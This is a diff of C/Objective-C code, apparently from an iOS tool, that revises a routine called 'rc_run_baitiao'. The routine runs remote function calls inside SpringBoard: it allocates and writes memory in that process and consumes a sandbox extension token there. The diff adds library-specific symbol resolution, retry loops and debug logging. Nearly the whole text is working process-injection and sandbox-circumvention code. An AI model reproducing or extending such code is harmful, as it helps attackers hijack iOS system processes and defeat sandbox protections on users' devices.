@@ -6530,10 +6530,10 @@ static int bt_subviews(rc_pmb_ctx *c, uint64_t view, uint64_t *out, int max)
 // ===========================================================================
 int rc_run_baitiao(int action)
 {
-    NSLog(@"[rc] BUILD baitiao-5-corn %s %s (%s)", __DATE__, __TIME__,
+    NSLog(@"[rc] BUILD baitiao-6-corn %s %s (%s)", __DATE__, __TIME__,
           action == 0 ? "hide" : action == 2 ? "corn" : "restore");
     {
-        NSString *ver = [NSString stringWithFormat:@"baitiao-5-corn %s %s\n",
+        NSString *ver = [NSString stringWithFormat:@"baitiao-6-corn %s %s\n",
                                                    __DATE__, __TIME__];
         [[ver dataUsingEncoding:NSUTF8StringEncoding]
             writeToFile:[NSHomeDirectory()
@@ -6571,20 +6571,29 @@ int rc_run_baitiao(int action)
     }
     if (nthreads < 1 || !tro) return -1;
 
-    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
-    if (!setjmpFn)
-        setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
-    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
-    uint64_t memsetFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memset");
-    uint64_t strtofFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "strtof");
-    uint64_t objcGetClassFn =
-        (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_getClass");
-    g_rcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
-    uint64_t lroundFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "lround");
-    uint64_t rectWGetFn =
-        (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "CGRectGetWidth");
-    uint64_t rectHGetFn =
-        (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "CGRectGetHeight");
+    // baitiao-6: resolve remote-call targets from their owning system
+    // libraries, not RTLD_DEFAULT.  In baitiao-5 dlsym(RTLD_DEFAULT,
+    // "malloc") returned 0x186798c18 (vs 0x191fd0c18 in v2-v4) -- a
+    // different image's malloc that faults when executed in SpringBoard,
+    // killing the session before corn consume.  Calibration runs later
+    // (after windows) and was not the cause.
+    void *sysLib = dlopen("/usr/lib/libSystem.B.dylib", RTLD_NOW);
+    void *objcLib = dlopen("/usr/lib/libobjc.A.dylib", RTLD_NOW);
+    void *cgLib = dlopen("/System/Library/Frameworks/CoreGraphics.framework/CoreGraphics", RTLD_NOW);
+    #define BT_SYM(lib, name) ((uint64_t)(uintptr_t)((lib) ? dlsym((lib), (name)) : NULL) ?: \
+                               (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, (name)))
+    uint64_t setjmpFn = BT_SYM(sysLib, "setjmp");
+    if (!setjmpFn) setjmpFn = BT_SYM(sysLib, "_setjmp");
+    uint64_t mallocFn = BT_SYM(sysLib, "malloc");
+    uint64_t memsetFn = BT_SYM(sysLib, "memset");
+    uint64_t strtofFn = BT_SYM(sysLib, "strtof");
+    uint64_t objcGetClassFn = BT_SYM(objcLib, "objc_getClass");
+    g_rcMsgSend = BT_SYM(objcLib, "objc_msgSend");
+    uint64_t lroundFn = BT_SYM(sysLib, "lround");
+    uint64_t rectWGetFn = BT_SYM(cgLib, "CGRectGetWidth");
+    uint64_t rectHGetFn = BT_SYM(cgLib, "CGRectGetHeight");
+    NSLog(@"[rc] baitiao: sym malloc=%#llx memset=%#llx msgSend=%#llx setjmp=%#llx",
+          mallocFn, memsetFn, g_rcMsgSend, setjmpFn);
     uint64_t sbConsumeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
                                             "sandbox_extension_consume");
     void *sbLib = dlopen("/usr/lib/libsystem_sandbox.dylib", RTLD_NOW);
@@ -6664,9 +6673,17 @@ int rc_run_baitiao(int action)
     size_t offPath = cur;  cur += 0xb0;
     size_t offToken = cur; cur += 0x160;
     if (cur > sizeof(tbl)) { NSLog(@"[rc] baitiao: table overflow"); goto out_sess; }
-    uint64_t buf = rc_session_call(&s, mallocFn, (uint64_t[]){0x1000}, 1,
-                                   8000);
-    if (!buf) goto out_sess;
+    uint64_t buf = 0;
+    for (int try_ = 0; try_ < 2; try_++) {
+        buf = rc_session_call(&s, mallocFn, (uint64_t[]){0x1000}, 1, 8000);
+        NSLog(@"[rc] baitiao: remote malloc try=%d buf=%#llx", try_, buf);
+        if (bt_ptr_ok(buf)) break;
+        buf = 0;  // faulted call echoes arg (0x1000); do not continue
+    }
+    if (!buf) {
+        NSLog(@"[rc] baitiao: remote malloc failed, aborting (no hang)");
+        goto out_sess;
+    }
     rc_session_call(&s, memsetFn, (uint64_t[]){buf, 0, 0x1000}, 3, 8000);
     sh_spill(&s, setjmpFn, buf, tbl, cur);
 
@@ -6680,10 +6697,17 @@ int rc_run_baitiao(int action)
         sh_spill(&s, setjmpFn, buf + offPath, pbuf, strlen(pbuf) + 1);
         sh_spill(&s, setjmpFn, buf + offToken, cornToken,
                  strlen(cornToken) + 1);
-        int64_t handle = (int64_t)rc_session_call(&s, sbConsumeFn,
-            (uint64_t[]){buf + offToken}, 1, 8000);
-        NSLog(@"[rc] baitiao: corn consume handle=%lld", (long long)handle);
-        if (handle < 0) goto out_sess;
+        int64_t handle = -1;
+        for (int try_ = 0; try_ < 2 && handle < 0; try_++) {
+            handle = (int64_t)rc_session_call(&s, sbConsumeFn,
+                (uint64_t[]){buf + offToken}, 1, 8000);
+            NSLog(@"[rc] baitiao: corn consume try=%d handle=%lld",
+                  try_, (long long)handle);
+        }
+        if (handle < 0) {
+            NSLog(@"[rc] baitiao: corn consume failed, aborting (no hang)");
+            goto out_sess;
+        }
         uint64_t strCls = rc_nsclass("NSString");
         uint64_t imgCls = rc_nsclass("UIImage");
         ivCls = rc_nsclass("UIImageView");
